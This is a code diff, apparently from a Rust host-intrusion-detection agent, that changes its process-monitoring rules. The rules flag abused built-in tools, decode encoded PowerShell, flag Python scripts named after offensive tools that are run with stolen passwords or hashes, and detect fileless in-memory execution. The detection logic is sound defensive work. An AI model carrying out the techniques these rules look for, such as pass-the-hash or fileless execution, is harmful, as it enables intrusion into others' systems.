+                .detail("The program looks for open ports or weak spots on other machines. Administrators and monitoring use it too, so the same program of the same user is reported once. An intruder uses it to find out where to go next."),
         );
     }
 
@@ -1532,31 +2010,36 @@ fn evaluate_on(
             .detail("A process was started with a command that clears Windows event logs. If it succeeds, Windows records that and log.cleared is raised as well."),
         );
     }
-    if let Some(why) = lolbin(&name, &p.cmdline) {
-        out.push(
-            base(
-                "proc.lolbin",
-                Severity::High,
-                format!("Suspicious use of {} (pid {})", p.name, p.pid),
-                p,
-            )
-            .detail(format!(
-                "{}. Built-in tools are abused this way to fetch and run attacker code.",
-                why
-            )),
-        );
+    if let Some(why) = lolbin(&name, &line) {
+        let mut f = base(
+            "proc.lolbin",
+            Severity::High,
+            format!("Suspicious use of {} (pid {})", p.name, p.pid),
+            p,
+        )
+        .detail(format!(
+            "{}. Built-in tools are abused this way to fetch and run attacker code.",
+            why
+        ));
+        let code = matches!(name.as_str(), "powershell" | "pwsh")
+            .then(|| commands::encoded(&p.cmdline))
+            .flatten();
+        // Management tools do this all day on Windows, each time the same way.
+        if windows {
+            let parent = ancestors.first().map_or("", |a| a.exe.as_str());
+            let what = without_numbers(code.as_deref().unwrap_or(&p.cmdline));
+            f = f.key(same_key(&[&same_program(parent), &what]));
+        }
+        out.push(f.ev(
+            "decoded",
+            crate::util::clip(&code.unwrap_or_default(), 1000),
+        ));
     }
 
     if !p.exe.is_empty() {
-        if p.exe.starts_with("/memfd:") {
+        if memory::is(&p.exe) {
             // A memfd always reads "(deleted)", so it is judged here only.
-            // runc re-executes itself from one on every container start.
-            if !p.exe.contains("runc") {
-                out.push(
-                    base("proc.fileless", Severity::High, format!("Fileless execution: {} (pid {})", p.name, p.pid), p)
-                        .detail("The process runs from an anonymous in-memory file (memfd), a technique for leaving no binary on disk."),
-                );
-            }
+            out.push(memory::fileless(p));
         } else if deleted_outside_system(&p.exe) {
             out.push(deleted_exe(p));
         }
@@ -1583,7 +2066,7 @@ fn evaluate_on(
             // everyone's.
             let allowed = |f: &String| {
                 let paths = &cfg.allow.process_paths;
-                !f.contains("/../") && paths.iter().any(|a| f.starts_with(a.as_str()))
+                !f.contains("/../") && paths.iter().any(|a| below(f, a, cfg!(windows)))
             };
             let dropped = dropped_file(p).filter(|f| !allowed(f));
             if let Some((file, s)) = dropped.and_then(|f| Some((f, service()?))) {
@@ -1592,6 +2075,60 @@ fn evaluate_on(
         }
     }
     out
+}
+
+/// An attack tool that is a script, given to Python.
+fn tool_script(p: &ProcInfo) -> Option<Finding> {
+    // (Started by itself, a script gives the process its name.)
+    let python = |n: &str| match n {
+        "py" => "python".to_string(),
+        n => n.to_string(),
+    };
+    let args = arguments(p);
+    let names = [&*p.name, program_name(&p.exe)].map(|n| python(&norm_name(n)));
+    let file = names
+        .iter()
+        .filter(|n| shells::versioned(n, "python"))
+        .find_map(|n| match runs(n, &args) {
+            Some(Runs::Script(s)) => Some(s),
+            _ => None,
+        })?;
+    let script = basename(file).to_ascii_lowercase();
+    // `user:password@host`, or a hash in place of the password. (Not
+    // `mailto:a@example.com`, nor the `--smtp=a:b@example.com` of others.)
+    let target = |a: &str| {
+        let other = a.starts_with('-') || a.contains("://") || a.starts_with("mailto:");
+        let parts = a.split_once('@').filter(|_| !other);
+        parts.is_some_and(|(who, host)| who.contains(':') && !host.is_empty())
+    };
+    let fits = args
+        .iter()
+        .any(|a| a.eq_ignore_ascii_case("-hashes") || target(a));
+    let sure = SCRIPTS_HIGH.contains(&script.as_str());
+    if !sure && !SCRIPTS_MEDIUM.contains(&script.as_str()) {
+        return None;
+    }
+    let title = format!(
+        "Offensive security tool running: {} (pid {})",
+        script, p.pid
+    );
+    let severity = if sure || fits {
+        Severity::High
+    } else {
+        Severity::Medium
+    };
+    let mut f = base("proc.attack_tool", severity, title, p)
+        .detail("Python runs a script with the name of a well-known offensive security tool. It is used to take over other machines with passwords or hashes that were stolen.");
+    if !sure {
+        f = f.key(same_key(&[
+            "script",
+            &same_program(file),
+            severity.as_str(),
+        ]));
+        f.detail
+            .push_str(" It may also be a script of your own: the same file of the same user is reported once.");
+    }
+    Some(f.ev("script", file))
 }
 
 fn service_shell(
@@ -1697,7 +2234,7 @@ fn allowed_shell(p: &ProcInfo, service: &ProcInfo, by: &str) -> Finding {
 /// directory, where package upgrades replace binaries under running programs.
 fn deleted_outside_system(exe: &str) -> bool {
     exe.ends_with(" (deleted)")
-        && !exe.starts_with("/memfd:")
+        && !memory::is(exe)
         && !["/usr/", "/bin/", "/sbin/", "/lib", "/opt/", "/snap/"]
             .iter()
             .any(|d| exe.starts_with(d))
@@ -2006,6 +2543,7 @@ pub struct ProcMon {
     kills: Kills,
     /// (program, uid) -> its crashes.
     crashes: HashMap<(String, u32), Crashes>,
+    memory: memory::Judged,
 }
 
 /// An allowed command is reported when first used, then this often.
@@ -2067,6 +2605,22 @@ fn program(_p: &ProcInfo) -> Option<Program> {
     None
 }
 
+/// Can `a` have started something at `time`? Windows keeps the number of a
+/// parent that is gone, and gives it to somebody else. (0: not known.)
+pub(super) fn before(a: &ProcInfo, time: u64) -> bool {
+    a.start == 0 || time == 0 || a.start <= time + 5
+}
+
+/// Does this file lie below a path of `allow.process_paths`? Paths have no
+/// case on Windows.
+fn below(path: &str, allowed: &str, windows: bool) -> bool {
+    path.starts_with(allowed)
+        || windows
+            && path
+                .to_lowercase()
+                .starts_with(allowed.to_lowercase().as_str())
+}
+
 impl ProcMon {
     /// Evaluate processes that appeared since the previous pass, and those
     /// the kernel reported starting in between (`captured`), which may
@@ -2078,7 +2632,7 @@ impl ProcMon {
         captured: Vec<Captured>,
     ) -> Vec<Finding> {
         #[allow(unused_mut)]
-        let mut out = self.scan_asking(cfg, procs, &captured, program, started_by);
+        let mut out = self.scan_asking(cfg, procs, &captured, program, started_by, memory::now);
         #[cfg(target_os = "linux")]
         out.extend(self.socket_scan(cfg, procs, outbound_tcp_stdio));
         out
@@ -2092,7 +2646,10 @@ impl ProcMon {
         captured: &[Captured],
         program: impl Fn(&ProcInfo) -> Option<Program>,
     ) -> Vec<Finding> {
-        self.scan_asking(cfg, procs, captured, program, |_| StartedBy::System)
+        let system = |_: &ProcInfo| StartedBy::System;
+        self.scan_asking(cfg, procs, captured, program, system, |_| {
+            memory::Now::Alone
+        })
     }
 
     fn scan_asking(
@@ -2102,6 +2659,7 @@ impl ProcMon {
         captured: &[Captured],
         program: impl Fn(&ProcInfo) -> Option<Program>,
         started_by: impl Fn(&ProcInfo) -> StartedBy,
+        in_memory: impl Fn(&ProcInfo) -> memory::Now,
     ) -> Vec<Finding> {
         let me = std::process::id();
         let looked = Instant::now();
@@ -2113,7 +2671,13 @@ impl ProcMon {
             if c.p.pid == me || c.p.ppid == me || c.ancestors.iter().any(|a| a.pid == me) {
                 continue;
             }
-            out.extend(evaluate_captured(c, cfg));
+            let id = (c.p.pid, c.p.start);
+            let mut found = evaluate_captured(c, cfg);
+            let unsure = c.memory == memory::Start::Unsure;
+            self.memory.note(id, &mut found, unsure);
+            #[cfg(target_os = "linux")]
+            self.memory.started(&c.p, &c.memory);
+            out.append(&mut found);
             if deleted_outside_system(&c.p.exe) {
                 self.deleted.insert((c.p.pid, c.p.start));
             }
@@ -2174,19 +2738,28 @@ impl ProcMon {
             );
         }
         let by_pid: HashMap<u32, &ProcInfo> = procs.iter().map(|p| (p.pid, p)).collect();
-        for &i in &fresh {
-            let p = &procs[i];
+        // (One that was there at the last pass began before: the clock was set.)
+        let reused = |child: &ProcInfo, a: &ProcInfo| {
+            cfg!(windows) && !before(a, child.start) && !self.seen.contains_key(&(a.pid, a.start))
+        };
+        let above = |p: &ProcInfo| {
             let mut ancestors = Vec::new();
+            let mut child = p;
             let mut cur = p.ppid;
             for _ in 0..3 {
                 match by_pid.get(&cur) {
-                    Some(a) if a.pid != p.pid && a.pid != 0 => {
+                    Some(a) if a.pid != p.pid && a.pid != 0 && !reused(child, a) => {
                         ancestors.push(*a);
-                        cur = a.ppid;
+                        (cur, child) = (a.ppid, *a);
                     }
                     _ => break,
                 }
             }
+            ancestors
+        };
+        for &i in &fresh {
+            let p = &procs[i];
+            let ancestors = above(p);
             if ancestors.iter().any(|a| a.pid == me) {
                 continue;
             }
@@ -2194,13 +2767,25 @@ impl ProcMon {
                 self.deleted.insert((p.pid, p.start));
             }
             let by = services_started_by(ancestors.iter().copied(), cfg, &started_by);
-            out.extend(evaluate_by(p, &ancestors, &by, cfg));
+            let mut found = evaluate_by(p, &ancestors, &by, cfg);
+            let unsure = memory::is(&p.exe) && in_memory(p) != memory::Now::Alone;
+            self.memory.note((p.pid, p.start), &mut found, unsure);
+            out.append(&mut found);
             #[cfg(target_os = "linux")]
             if let Some(pipe) = pipe_of_running(p) {
                 self.pipes.note(p, ancestors.first().copied(), pipe, looked);
             }
             self.kills.note(p, &ancestors, cfg, looked);
         }
+        let again = |i: usize| match fresh.contains(&i) {
+            true => Vec::new(), // just done
+            false => {
+                let ancestors = above(&procs[i]);
+                let by = services_started_by(ancestors.iter().copied(), cfg, &started_by);
+                evaluate_by(&procs[i], &ancestors, &by, cfg)
+            }
+        };
+        out.extend(self.memory.settle(cfg, procs, &in_memory, again));
         // Once all are known: either end of a pipe can come first.
         out.extend(self.pipes.joined(cfg, looked));
         out.extend(self.kills.judged(looked));
@@ -2376,6 +2961,8 @@ pub struct Captured {
     /// The pipe a program that fetches or decodes writes to, or the one a
     /// shell or interpreter reads from.
     pub pipe: Option<u64>,
+    /// What is known about a program that ran from memory.
+    pub memory: memory::Start,
 }
 
 #[cfg(target_os = "linux")]
@@ -2474,6 +3061,37 @@ pub fn evaluate_captured(c: &Captured, cfg: &Config) -> Vec<Finding> {
     evaluate_by(&c.p, &anc, &c.started_by, cfg)
 }
 
+/// Why something that a service did is not high.
+pub(super) const NOT_OF_SYSTEM: &str = " Nothing shows that the system started this service, and not somebody with an account on this host, so this is rated medium.";
+
+/// The process rules for a start that only Windows' own record tells of: it
+/// had ended before the agent looked. `of_system`: did the system start this
+/// service?
+pub(super) fn evaluate_ended(
+    c: &Captured,
+    cfg: &Config,
+    of_system: &dyn Fn(&ProcInfo) -> bool,
+) -> Vec<Finding> {
+    let above: Vec<&ProcInfo> = c.ancestors.iter().collect();
+    let mut found = evaluate_by(&c.p, &above, &[StartedBy::System; 3], cfg);
+    // Installers and updates run from temp folders all day and end at once.
+    found.retain(|f| f.rule != "proc.suspicious_path");
+    // Whoever tries a web server on their own desktop is no reason to cut the
+    // host off.
+    for f in found.iter_mut().filter(|f| f.rule == "proc.service_shell") {
+        let pid = f.evidence.get("service_pid").cloned().unwrap_or_default();
+        let service = above.iter().find(|a| a.pid.to_string() == pid);
+        if f.evidence.contains_key("doubt") {
+            f.severity = Severity::Medium;
+            f.detail = f.detail.replace("rated high, not critical", "rated medium");
+        } else if !service.is_some_and(|s| of_system(s)) {
+            f.severity = Severity::Medium;
+            f.detail.push_str(NOT_OF_SYSTEM);
+        }
+    }
+    found
+}
+
 /// Capture a process that has just started a new program. Done at once,
 /// from the event thread: a short-lived program is gone a moment later.
 #[cfg(target_os = "linux")]
@@ -2485,6 +3103,7 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         ..Default::default()
     };
     let mut pipe = None;
+    let mut held = None;
     if let Some((name, ppid, start)) = stat.as_deref().and_then(parse_stat) {
         // `base64 -d` on a few bytes is gone just as soon.
         if let Some(fd) = pipe_fd(&norm_name(&name)) {
@@ -2492,24 +3111,30 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         }
         if ppid != me && is_shell(&norm_name(&name)) {
             (shell.name, shell.ppid, shell.start) = (name, ppid, start);
+            // (Anything can call itself a shell, and be gone before its
+            // command is read.)
+            held = memory::running(pid, None).filter(memory::Running::in_memory);
             await_exec(&mut shell, &Until::Now);
         }
     }
     // The program next: on a fast machine a short-lived one has exited, and
     // its /proc entry lost the path, within a millisecond.
-    let exe = std::fs::read_link(format!("/proc/{}/exe", pid))
-        .map(|p| p.to_string_lossy().into_owned())
-        .ok();
+    let first = memory::running(pid, held.as_ref());
     // Gone already: what is known of it is filled in from the file it
     // executed (kevents, fanotify) before it is judged.
-    let mut p = read_proc(pid, users).unwrap_or(ProcInfo {
-        pid,
-        ..Default::default()
-    });
+    let nothing = || {
+        let p = ProcInfo {
+            pid,
+            ..Default::default()
+        };
+        (p, None)
+    };
+    let (mut p, mut running) = read_proc_only(pid, users, first.as_ref()).unwrap_or_else(nothing);
+    let mut seen_as = None;
     if shell.start != 0 {
         // Whatever it is by now, a shell is what started.
         if p.start != shell.start || norm_name(&p.name) != norm_name(&shell.name) {
-            p.exe = String::new();
+            running = None;
             p.cmdline = String::new();
         }
         (p.name, p.ppid, p.start) = (shell.name, shell.ppid, shell.start);
@@ -2518,18 +3143,20 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
             .as_ref()
             .filter(|s| is_shell(&norm_name(&s.name)))
         {
-            p.exe.clone_from(&s.exe);
+            running = memory::Running::called(&s.exe, [running, first, held]);
+            seen_as = Some(s.exe.clone());
+        } else if running.is_none() {
+            running = held;
         }
         if !shell.cmdline.is_empty() {
             p.cmdline = shell.cmdline;
         }
         p.shell = shell.shell;
-    }
-    if p.exe.is_empty() {
-        p.exe = exe
-            .filter(|_| shell.start == 0)
-            .or_else(|| super::kevents::exec_path(pid))
-            .unwrap_or_default();
+    } else {
+        running = match running {
+            Some(r) => Some(r.or_held(first)),
+            None => first,
+        };
     }
     if p.ppid == me {
         return None;
@@ -2547,14 +3174,29 @@ pub fn capture(pid: u32, users: &HashMap<u32, String>, me: u32) -> Option<Captur
         ancestors.push(a);
     }
     let socket = top_socket_shell(&p, &ancestors);
+    let program = program(&p);
+    // Last: it can take a moment.
+    let (exe, memory) = match (running, seen_as) {
+        (Some(r), _) => r.judge_start(p.ppid),
+        (None, Some(exe)) => {
+            let start = memory::Start::of(&exe);
+            (exe, start)
+        }
+        (None, None) => Default::default(),
+    };
+    p.exe = match exe.is_empty() {
+        true => super::kevents::exec_path(pid).unwrap_or_default(),
+        false => exe,
+    };
     Some(Captured {
         opened: false,
-        program: program(&p),
+        program,
         p,
         started_by: Vec::new(),
         ancestors,
         socket,
         pipe,
+        memory,
     })
 }
 
@@ -2709,7 +3351,7 @@ pub fn capture_opened(
             }
         }
     } else if matches!(basename(path), "pkill" | "pgrep" | "killall")
-        || super::extended::wants_arguments(path, ppid)
+        || super::extended::wants_arguments(path, ppid, &p.user)
     {
         // Whom it kills is in its command line only, and it is gone long
         // before the next pass. (On Debian pkill is a link to pgrep.)
@@ -2742,6 +3384,7 @@ pub fn capture_opened(
         ancestors,
         socket,
         pipe,
+        memory: Default::default(),
     };
     Some((opened, Some(c)))
 }
@@ -2936,7 +3579,7 @@ pub(super) fn allowed(p: &ProcInfo, cfg: &Config) -> bool {
                 .allow
                 .process_paths
                 .iter()
-                .any(|pre| p.exe.starts_with(pre.as_str())))
+                .any(|pre| below(&p.exe, pre, cfg!(windows))))
 }
 
 /// Processes holding credentials or running as the system: a tracer
@@ -3025,7 +3668,7 @@ pub fn ptrace_finding(
         return None;
     }
     let shady = suspicious_path(&tracer.exe).is_some()
-        || tracer.exe.starts_with("/memfd:")
+        || memory::is(&tracer.exe)
         || tracer.exe.ends_with(" (deleted)");
     let sev = if sensitive || write || shady {
         Severity::High
@@ -3223,6 +3866,156 @@ pub fn holder_of(path: &std::path::Path) -> Option<u32> {
     None
 }
 
+/// Windows' own limit. (Cut shorter, a command could hide behind white space.)
+pub(super) const LONGEST_COMMAND: usize = 32_767;
+
+/// What the kernel answers when asked for a command line.
+#[cfg(windows)]
+enum Said {
+    Line(String),
+    /// The process is gone, or may not be asked.
+    Nothing,
+    /// Before Windows 8.1.
+    CannotSay,
+}
+
+/// Microsoft does not describe this question. Task managers have asked it for
+/// years, and it takes microseconds, where PowerShell takes a second.
+#[cfg(windows)]
+fn kernel_cmdline(p: &ProcInfo) -> Said {
+    use windows_sys::Wdk::System::Threading::{
+        NtQueryInformationProcess, ProcessCommandLineInformation,
+    };
+    use windows_sys::Win32::Foundation::{
+        CloseHandle, STATUS_INVALID_INFO_CLASS, STATUS_NOT_IMPLEMENTED,
+    };
+    use windows_sys::Win32::System::Threading::{OpenProcess, PROCESS_QUERY_LIMITED_INFORMATION};
+    let sane = 1..=2 * LONGEST_COMMAND + 64;
+    let mut buf: Vec<u64> = Vec::new();
+    let mut status = -1;
+    // SAFETY: the process is asked for the size first, then given a buffer of
+    // the size it is told; the handle is closed.
+    unsafe {
+        let h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, 0, p.pid);
+        if h.is_null() {
+            return Said::Nothing;
+        }
+        // Its number may be somebody else's by now.
+        if p.start == 0 || created(h) == p.start {
+            let mut n = 0;
+            let class = ProcessCommandLineInformation;
+            status = NtQueryInformationProcess(h, class, std::ptr::null_mut(), 0, &mut n);
+            if sane.contains(&(n as usize)) {
+                buf = vec![0; n as usize / 8 + 1];
+                let size = std::mem::size_of_val(&buf[..]) as u32;
+                status = NtQueryInformationProcess(h, class, buf.as_mut_ptr().cast(), size, &mut n);
+            }
+        }
+        CloseHandle(h);
+    }
+    if buf.is_empty() && matches!(status, STATUS_INVALID_INFO_CLASS | STATUS_NOT_IMPLEMENTED) {
+        return Said::CannotSay;
+    }
+    if status < 0 || buf.is_empty() {
+        return Said::Nothing;
+    }
+    match text_in(&buf) {
+        Some(line) => Said::Line(line.trim().to_string()),
+        None => Said::Nothing,
+    }
+}
+
+/// The text of a UNICODE_STRING at the start of this buffer: its length in
+/// bytes, and its address, which lies in the same buffer.
+#[cfg(any(windows, test))]
+fn text_in(buf: &[u64]) -> Option<String> {
+    const WORD: usize = std::mem::size_of::<usize>();
+    let bytes: Vec<u8> = buf.iter().flat_map(|w| w.to_ne_bytes()).collect();
+    let len = u16::from_ne_bytes(bytes.get(..2)?.try_into().ok()?);
+    let at = usize::from_ne_bytes(bytes.get(WORD..2 * WORD)?.try_into().ok()?);
+    let from = at.checked_sub(buf.as_ptr() as usize)?;
+    let text = bytes.get(from..from.checked_add(len.into())?)?;
+    let text = text.as_chunks().0.iter().map(|b| u16::from_ne_bytes(*b));
+    Some(String::from_utf16_lossy(&text.collect::<Vec<_>>()))
+}
+
+/// When a process was created: milliseconds since 1970, or 0.
+#[cfg(windows)]
+fn created(process: windows_sys::Win32::Foundation::HANDLE) -> u64 {
+    use windows_sys::Win32::Foundation::FILETIME;
+    let mut t = [FILETIME::default(); 4];
+    let [born, ended, kernel, user] = &mut t;
+    // SAFETY: four places for four times.
+    let ok = unsafe {
+        windows_sys::Win32::System::Threading::GetProcessTimes(process, born, ended, kernel, user)
+    };
+    if ok == 0 {
+        return 0;
+    }
+    // (Counted from 1601, in steps of 100 ns.)
+    let steps = u64::from(t[0].dwHighDateTime) << 32 | u64::from(t[0].dwLowDateTime);
+    (steps / 10_000).saturating_sub(11_644_473_600_000)
+}
+
+/// Asks about a process in a thread of its own. `None`: no answer in time.
+///
+/// A command line lies in the memory of the process itself, and that can be a
+/// file on a server that says nothing. The kernel then waits for it, and would
+/// have this agent wait as well. What hangs is not asked again, and where too
+/// many do nothing is.
+#[cfg_attr(not(windows), allow(dead_code))]
+fn in_time<T: Send + 'static>(
+    p: &ProcInfo,
+    ask: impl FnOnce(&ProcInfo) -> T + Send + 'static,
+) -> Option<T> {
+    const WAIT: Duration = Duration::from_millis(500);
+    const MOST: usize = 32;
+    /// Those that have not answered yet.
+    static ASKED: Mutex<Vec<(u32, u64)>> = Mutex::new(Vec::new());
+    let asked = || ASKED.lock().unwrap_or_else(|e| e.into_inner());
+    let id = (p.pid, p.start);
+    {
+        let mut asked = asked();
+        if asked.len() >= MOST || asked.contains(&id) {
+            return None;
+        }
+        asked.push(id);
+    }
+    let (tx, rx) = std::sync::mpsc::channel();
+    let q = p.clone();
+    let thread = std::thread::Builder::new().spawn(move || {
+        let answer = ask(&q);
+        asked().retain(|a| *a != id);
+        let _ = tx.send(answer);
+    });
+    if thread.is_err() {
+        asked().retain(|a| *a != id);
+        return None;
+    }
+    let answer = rx.recv_timeout(WAIT).ok();
+    if answer.is_none() {
+        let others = match asked().len() >= MOST {
+            true => ", nor any other before some of these have ended",
+            false => "",
+        };
+        crate::warn!("{} (pid {}) holds up whoever asks for its command line. Rules that go by that do not see this process{}", p.name, p.pid, others);
+    }
+    answer
+}
+
+/// The command line of any process, if it takes no more than a question.
+#[cfg_attr(not(windows), allow(dead_code))]
+pub(super) fn ask_kernel(p: &mut ProcInfo) {
+    #[cfg(windows)]
+    if p.cmdline.is_empty() {
+        if let Some(Said::Line(l)) = in_time(p, kernel_cmdline) {
+            p.cmdline = l;
+        }
+    }
+    #[cfg(not(windows))]
+    let _ = p;
+}
+
 /// On Windows the process snapshot has no command line; fetch it for the
 /// handful of program names whose arguments matter.
 #[cfg(windows)]
@@ -3247,6 +4040,15 @@ fn fill_cmdline(p: &mut ProcInfo) {
     if !p.cmdline.is_empty() || !INTERESTING.contains(&norm_name(&p.name).as_str()) {
         return;
     }
+    match in_time(p, kernel_cmdline) {
+        Some(Said::Line(l)) => p.cmdline = l,
+        Some(Said::CannotSay) => ask_powershell(p),
+        Some(Said::Nothing) | None => {}
+    }
+}
+
+#[cfg(windows)]
+fn ask_powershell(p: &mut ProcInfo) {
     let script = format!(
         "(Get-WmiObject Win32_Process -Filter \"ProcessId={}\").CommandLine",
         p.pid
@@ -3271,6 +4073,7 @@ pub fn list() -> Vec<ProcInfo> {
     // the ones kept here: past this much, only the start of each is.
     const CMDLINES: usize = 32 << 20;
     let mut kept = 0;
+    let began = Instant::now();
     let users = crate::detect::accounts::uid_names();
     let mut out = Vec::new();
     let Ok(rd) = std::fs::read_dir("/proc") else {
@@ -3289,62 +4092,44 @@ pub fn list() -> Vec<ProcInfo> {
             out.push(p);
         }
     }
+    memory::looked_at_all(began);
     out
 }
 
-/// Capped: a process can make its own command line gigabytes long.
+/// So much of a command line is read: a process can make its own gigabytes
+/// long.
+#[cfg(target_os = "linux")]
+const CMDLINE: u64 = 16_384;
+
 #[cfg(target_os = "linux")]
 fn read_cmdline(pid: u32) -> String {
-    crate::util::read_capped(format!("/proc/{}/cmdline", pid), 16_384)
-        .map(|b| {
-            let s: String = String::from_utf8_lossy(&b)
-                .chars()
-                .map(|c| if c == '\0' { ' ' } else { c })
-                .collect();
-            crate::util::clip(s.trim(), 4096)
-        })
+    crate::util::read_capped(format!("/proc/{}/cmdline", pid), CMDLINE)
+        .map(|b| one_line(&b))
         .unwrap_or_default()
 }
 
-/// `lxc-attach`, and with it Proxmox's `pct exec` and `pct enter`, runs from a
-/// copy of itself in memory, so that a container can't overwrite the program.
-/// Anyone can give a memfd that name: only the same content counts.
-#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
-fn is_copy_of(exe: &str, running: &std::path::Path, installed: &std::path::Path) -> bool {
-    const MOST: u64 = 1 << 20;
-    let size = |p: &std::path::Path| std::fs::metadata(p).ok().map(|m| m.len());
-    let read = |p: &std::path::Path| crate::util::read_capped(p, MOST);
-    exe == "/memfd:lxc-attach (deleted)"
-        && size(installed).is_some_and(|n| n > 0 && n <= MOST && size(running) == Some(n))
-        && read(installed).is_some_and(|b| read(running) == Some(b))
-}
-
-/// Does this program run from memory, as its path says? A file can have such a
-/// name in a file system that a user made, and that never answers.
 #[cfg(target_os = "linux")]
-fn in_memory(exe: &std::path::Path) -> bool {
-    use std::os::fd::{AsRawFd, FromRawFd};
-    static MEMORY: std::sync::OnceLock<Option<u64>> = std::sync::OnceLock::new();
-    let device = |p: &std::path::Path| Some(super::extended::places::at_once(p)?.id.0);
-    let memory = MEMORY.get_or_init(|| {
-        // SAFETY: a name that ends in a NUL byte; the new descriptor is owned
-        // by the File alone.
-        let fd = unsafe {
-            libc::syscall(
-                libc::SYS_memfd_create,
-                c"tripvex".as_ptr(),
-                libc::MFD_CLOEXEC,
-            )
-        };
-        let f = (fd >= 0).then(|| unsafe { std::fs::File::from_raw_fd(fd as i32) })?;
-        device(format!("/proc/self/fd/{}", f.as_raw_fd()).as_ref())
-    });
-    memory.is_some() && device(exe) == *memory
+fn one_line(cmdline: &[u8]) -> String {
+    let s = String::from_utf8_lossy(cmdline).replace('\0', " ");
+    crate::util::clip(s.trim(), 4096)
 }
 
 /// One process from `/proc/<pid>`, or None once it has gone.
 #[cfg(target_os = "linux")]
 pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
+    let (mut p, running) = read_proc_only(pid, users, None)?;
+    p.exe = running.map(|r| r.judge(p.ppid).0).unwrap_or_default();
+    Some(p)
+}
+
+/// The same, without its program yet: that can take a moment, and the process
+/// may not be there for so long. `before`: what it ran a moment ago.
+#[cfg(target_os = "linux")]
+fn read_proc_only(
+    pid: u32,
+    users: &HashMap<u32, String>,
+    before: Option<&memory::Running>,
+) -> Option<(ProcInfo, Option<memory::Running>)> {
     use std::os::unix::fs::MetadataExt;
     static OWN_NS: std::sync::OnceLock<(Option<PathBuf>, Option<PathBuf>)> =
         std::sync::OnceLock::new();
@@ -3358,16 +4143,7 @@ pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
     let stat = crate::util::read_lossy(dir.join("stat"))?;
     let (name, ppid, start) = parse_stat(&stat)?;
     let cmdline = read_cmdline(pid);
-    let mut exe = std::fs::read_link(dir.join("exe"))
-        .map(|p| p.to_string_lossy().to_string())
-        .unwrap_or_default();
-    const LXC_ATTACH: &str = "/usr/bin/lxc-attach";
-    if exe.starts_with("/memfd:")
-        && in_memory(&dir.join("exe"))
-        && is_copy_of(&exe, &dir.join("exe"), LXC_ATTACH.as_ref())
-    {
-        exe = LXC_ATTACH.to_string();
-    }
+    let running = memory::running(pid, before);
     let user = std::fs::metadata(&dir)
         .map(|m| {
             // A container's uids are not this host's accounts: naming
@@ -3385,20 +4161,20 @@ pub fn read_proc(pid: u32, users: &HashMap<u32, String>) -> Option<ProcInfo> {
                 .unwrap_or_else(|| m.uid().to_string())
         })
         .unwrap_or_default();
-    Some(ProcInfo {
+    let p = ProcInfo {
         pid,
         ppid,
         name,
-        exe,
+        exe: String::new(),
         cmdline,
         user,
         start,
         shell: None,
-    })
+    };
+    Some((p, running))
 }
 
 /// Parse `/proc/<pid>/stat` into (comm, ppid, starttime).
-#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
 pub fn parse_stat(stat: &str) -> Option<(String, u32, u64)> {
     let open = stat.find('(')?;
     let close = stat.rfind(')')?;
@@ -3410,8 +4186,7 @@ pub fn parse_stat(stat: &str) -> Option<(String, u32, u64)> {
 }
 
 /// `/proc/<pid>/stat`: does it have a terminal (tty_nr)?
-#[cfg(any(target_os = "linux", test))]
-fn has_terminal(stat: &str) -> bool {
+pub fn has_terminal(stat: &str) -> bool {
     let fields = stat.rfind(')').and_then(|i| stat.get(i + 1..));
     fields.is_some_and(|f| f.split_whitespace().nth(4).is_some_and(|t| t != "0"))
 }
@@ -3486,8 +4261,10 @@ pub fn list() -> Vec<ProcInfo> {
                     .unwrap_or(e.szExeFile.len());
                 let name = String::from_utf16_lossy(&e.szExeFile[..len]);
                 let mut exe = String::new();
+                let mut start = 0;
                 let h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, 0, e.th32ProcessID);
                 if !h.is_null() {
+                    start = created(h);
                     let mut buf = [0u16; 1024];
                     let mut n = buf.len() as u32;
                     if QueryFullProcessImageNameW(h, 0, buf.as_mut_ptr(), &mut n) != 0 {
@@ -3502,7 +4279,7 @@ pub fn list() -> Vec<ProcInfo> {
                     exe,
                     cmdline: String::new(),
                     user: String::new(),
-                    start: 0,
+                    start,
                     shell: None,
                 });
                 if Process32NextW(snap, &mut e) == 0 {
@@ -3536,6 +4313,60 @@ mod tests {
             shell: None,
         }
     }
+
+    /// So that nobody hides one behind many.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn more_arguments_than_are_read() {
+        for (many, read) in [(vec!["x"; 300], 256), (vec!["-v", &"y".repeat(20_000)], 5)] {
+            let mut child = std::process::Command::new("sh")
+                .args(["-c", "read x"])
+                .args(&many)
+                .stdin(std::process::Stdio::piped())
+                .spawn()
+                .unwrap();
+            let users = HashMap::new();
+            let args = (0..500).find_map(|_| {
+                std::thread::sleep(Duration::from_millis(10));
+                let p = read_proc(child.id(), &users)?;
+                real_arguments(&p).filter(|a| a.len() > 3)
+            });
+            child.kill().unwrap();
+            child.wait().unwrap();
+            let args = args.unwrap();
+            assert_eq!(args.len(), read + 1);
+            assert_eq!(args[read], CUT);
+        }
+    }
+
+    #[test]
+    fn arguments_one_by_one() {
+        let path = r#""C:\Program Files\x.exe" "client a R:socks" """#;
+        for (line, want) in [
+            ("x.exe client  R:socks", &["x.exe", "client", "R:socks"][..]),
+            (path, &[r"C:\Program Files\x.exe", "client a R:socks", ""]),
+            (r#"x --a="b c" \"d"#, &["x", "--a=b c", "\"d"]),
+            ("", &[]),
+        ] {
+            assert_eq!(quoted_words(line), want, "{}", line);
+        }
+        let mut me = p(std::process::id(), 1, "me", "", "");
+        #[cfg(target_os = "linux")]
+        {
+            assert_eq!(real_arguments(&me), None, "another process");
+            let stat = std::fs::read_to_string("/proc/self/stat").unwrap();
+            me.start = parse_stat(&stat).unwrap().2;
+            let own: Vec<String> = std::env::args().collect();
+            assert_eq!(real_arguments(&me), Some(own));
+            me.cmdline = read_cmdline(me.pid);
+            assert!(real_arguments(&me).is_some());
+            me.cmdline = "sh -c exec me".into();
+            assert_eq!(real_arguments(&me), None, "another program");
+        }
+        me.pid = 0;
+        assert_eq!(real_arguments(&me), None);
+    }
+
